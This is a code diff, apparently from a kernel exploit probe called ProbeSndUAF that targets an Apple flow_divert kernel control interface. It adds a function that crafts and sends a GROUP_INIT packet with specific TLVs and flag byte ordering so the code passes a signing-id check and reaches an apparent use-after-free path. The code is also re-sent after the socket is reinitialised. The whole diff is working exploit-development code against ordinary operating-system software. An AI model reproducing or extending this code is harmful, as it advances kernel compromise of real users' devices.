@@ -245,6 +245,35 @@ static size_t snd_build_result(uint8_t *buf, size_t cap, uint32_t conn_id_be,
     return off;
 }
 
+// GROUP_INIT (packet type 6, conn_id 0):
+//   TLV TOKEN_KEY (17) = 16 arbitrary bytes (required, size 1..1024)
+//   TLV FLAGS (29)     = FLOW_DIVERT_GROUP_FLAG_NO_APP_MAP (1) in host byte order
+//   (kernel handle_group_init stores the 4 flag bytes raw, no ntohl; on arm64 LE
+//    the bytes must be 01 00 00 00, otherwise flow_divert_add_proc_info fails
+//    the signing-id trie check with EPERM on the first sendto).
+static size_t snd_build_group_init(uint8_t *buf, size_t cap) {
+    if (cap < 64) return 0;
+    memset(buf, 0, 8);
+    buf[0] = 6; /* FLOW_DIVERT_PKT_GROUP_INIT; conn_id = 0 */
+    size_t off = 8;
+    uint8_t key[16];
+    memset(key, 0x42, sizeof key);
+    off += snd_put_tlv(buf + off, 17, key, sizeof key);
+    uint32_t flags_le = 1; /* FLOW_DIVERT_GROUP_FLAG_NO_APP_MAP, host order */
+    off += snd_put_tlv(buf + off, 29, &flags_le, sizeof flags_le);
+    return off;
+}
+
+static int snd_send_group_init(int kfd, const char *tag) {
+    uint8_t buf[128];
+    size_t n = snd_build_group_init(buf, sizeof buf);
+    errno = 0;
+    ssize_t r = send(kfd, buf, n, 0);
+    int e = errno;
+    [[ProbeLog shared] log:@"snduaf: %s group_init len=%zu -> %zd errno=%d(%s)", tag, n, r, e, strerror(e)];
+    return r == (ssize_t)n;
+}
+
 // Read packets from kctl fd until a CONNECT packet (type 1) is found.
 // Returns: 1 = got CONNECT (*out_conn_be = conn_id network order), 0 = timeout/other.
 static int snd_recv_connect(int kfd, uint32_t *out_conn_be, int timeout_ms,
@@ -512,6 +541,7 @@ void ProbeSndUAF(void) {
     [[ProbeLog shared] log:@"snduaf: kctl connect sentinel -> %s fd=%d unit=%u errno=%d(%s)",
         kfd >= 0 ? "OK" : "FAIL", kfd, kunit, ce, strerror(ce)];
     if (kfd < 0) return;
+    snd_send_group_init(kfd, "init");
 
     // Destination reachability test (plain UDP socket)
     struct sockaddr_in dst;
@@ -595,6 +625,7 @@ void ProbeSndUAF(void) {
             }
             kunit = ku2;
             krounds = 0;
+            snd_send_group_init(kfd, "reinit");
         }
 
         int opt_err = 0, sb_err = 0;
